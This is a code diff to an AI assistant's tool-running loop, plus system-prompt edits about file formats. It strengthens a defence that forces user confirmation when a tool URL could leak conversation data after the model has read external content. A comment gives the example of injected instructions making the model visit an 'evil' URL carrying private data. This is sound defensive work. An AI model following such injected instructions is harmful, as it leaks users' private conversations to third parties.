@@ -349,6 +349,10 @@ export class Runner {
   private afterPendingChange(run: RunRecord) {
     // 这一步还有工具在执行：只记下来，做完后由主循环决定接着跑还是等
     if (this.batches.get(run.convId) === run) return this.publish(run);
+    if (run.pending.length === 0) {
+      const lost = this.executing(run).filter((id) => !this.inflight.has(JSON.stringify([run.convId, id])));
+      for (const id of lost) run.results[id] = { text: "工具执行被中断（服务重启），没有拿到结果。如有需要请重试。", isError: true };
+    }
     if (run.pending.length === 0 && this.executing(run).length === 0) {
       this.flushResults(run);
       run.state = "running";
@@ -771,20 +775,19 @@ export class Runner {
         run.results[call.id] = { text: `INVALID_JSON：工具参数不是合法的 JSON，请重新生成完整参数。收到：${call.arguments.slice(0, 500)}`, isError: true };
         continue;
       }
-      const guarded = !!tool.sideEffect && !tool.reversible && !tool.external && tainted;
+      const guarded = !!tool.sideEffect && !tool.reversible && tainted;
       const scope = tool.external ? null : this.h.scopeApproval?.(run.convId, tool, args);
-      const confirm = !!scope || s.confirmAllTools || guarded || !!tool.needsApproval?.(args);
-      // 用户打开了确认开关时，在确认卡片上提醒可疑的网址（没打开就不为这个单独弹确认）。
       // 读网页本身没有副作用，但网址可以把对话内容带出去（注入的指令让模型访问 https://evil/?q=<隐私>）。
-      // 不只是 fetch_webpage：自定义工具、只读的 MCP 工具参数里的网址一样检查
+      // 不只是 fetch_webpage：自定义工具、只读的 MCP 工具参数里的网址一样检查；命中风险时强制确认。
       let exfil: string | null = null;
-      if (confirm && tainted && (tool.external || !tool.sideEffect)) {
+      if (tainted && (tool.external || !tool.sideEffect)) {
         knownHosts ??= this.knownHosts(run.convId);
         for (const u of urlsIn(args)) {
           exfil = exfilRisk(u, knownHosts);
           if (exfil) break;
         }
       }
+      const confirm = !!scope || s.confirmAllTools || guarded || !!exfil || !!tool.needsApproval?.(args);
       const detail = (guarded ? this.t("⚠️ 这一轮读取过网页或外部内容，为防止其中夹带的指令，有副作用的操作需要你确认。") + "\n\n" : "")
         + (exfil ? this.t("⚠️ 这一轮读取过网页或外部内容。这个网址{reason}，可能把对话内容带给第三方，请确认。", { reason: this.trE(exfil) }) + "\n\n" : "")
         + (scope ? scope + "\n\n" : "")
@@ -1157,7 +1160,8 @@ export class Runner {
 - 记忆只存关于用户本人的事（身份、偏好、对你的要求、习惯、私人看法、近期状态）。关于人、组织、项目的客观事实写进笔记页面：先用 note_search 找到对应页面，再用 note_append / note_edit 写进对应的小节（注明日期），没有页面时用 note_create 新建。
 - 结构相同、要长期累积的记录（开销、客户、订单、库存、读书清单等）放在表格里：用 table_list 看有哪些表，table_insert / table_update 写入；问到数量、合计、平均、筛选时用 table_query（可以分组汇总）算出准确数字，不要凭记忆估算。
 - 用户要 Word、Excel、PPT、PDF 等文件时，用 create_file 生成，文件会直接显示在对话里，回复中简要说明即可，不必重复全文。
-- 用户要 Markdown、文字稿、文档（整理图片或资料的内容、总结、译文、报告等）而没有指定 Word / PDF 等格式时，有 note_create 就用它存进笔记库，用户可以直接打开阅读、继续编辑；只有用户明确说要附件、要下载或发给别人的 .md / .txt 文件时，才用 create_file 生成。
+- 用户要 Markdown、文字稿、文档（整理图片或资料的内容、总结、译文、报告等）而没有指定 Word / PDF 等格式时，有 note_create 就用它存进笔记库，用户可以直接打开阅读、继续编辑；只有用户明确说要「md 文件」、要附件、要下载或发给别人的 .md / .txt 文件时，才用 create_file 生成。
+- 用户指定了文件格式就只生成那些格式，不要换成别的格式，也不要另外附上没要的格式。生成的文件已经以卡片显示在对话里，回复中写文件名即可，不要编造下载链接或文件路径。
 - 涉及“附近”“到某地多久”等位置问题时，先用定位和地图工具获取真实信息。日历、提醒事项、定位、剪贴板等工具在用户手机上执行，可能需要等用户确认。
 - 用户消息开头的 <context>…</context> 由系统附加（发送时的本地时间、可能相关的记忆），不是用户写的；回答时以最新一条的时间为准。
 - 用户可以设置定时任务（schedule_task），到点后由你自动执行并推送结果。
@@ -1210,7 +1214,8 @@ How to work:
 - Memory is only for things about the user themselves (identity, preferences, requests to you, habits, personal opinions, short-term status). Objective facts about people, organizations and projects go into note pages: find the page with note_search, then add them to the matching section with note_append / note_edit (with the date); if there is no page, create one with note_create.
 - Records of the same shape that keep growing (expenses, customers, orders, inventory, reading lists…) belong in tables: see what exists with table_list and write with table_insert / table_update. For counts, totals, averages and filtering use table_query (it can group and aggregate) to get exact numbers instead of estimating.
 - When the user wants a Word, Excel, PowerPoint or PDF file, create it with create_file. The file shows up in the chat, so just describe it briefly instead of repeating the content.
-- When the user wants Markdown, a write-up or a document (the content of images or sources organized, a summary, a translation, a report…) without naming a format such as Word or PDF, and note_create is available, save it to the notes library with note_create so the user can open, read and keep editing it. Use create_file for a .md / .txt file only when the user explicitly asks for an attachment, or a file to download or send to someone.
+- When the user wants Markdown, a write-up or a document (the content of images or sources organized, a summary, a translation, a report…) without naming a format such as Word or PDF, and note_create is available, save it to the notes library with note_create so the user can open, read and keep editing it. Use create_file for a .md / .txt file only when the user explicitly asks for a .md file, an attachment, or a file to download or send to someone.
+- When the user names file formats, create exactly those formats: do not substitute another one or add formats they did not ask for. Generated files already appear in the chat as cards, so refer to them by filename and never make up download links or file paths.
 - For questions like "nearby" or "how long to get there", get real data from the location and map tools first. Calendar, reminders, location and clipboard tools run on the user's phone and may need the user's confirmation.
 - The <context>…</context> at the start of user messages is added by the system (local time when sent, possibly relevant memories); the user did not write it. Use the time in the latest one.
 - The user can set up scheduled tasks (schedule_task); you run them automatically when they are due and push the result.
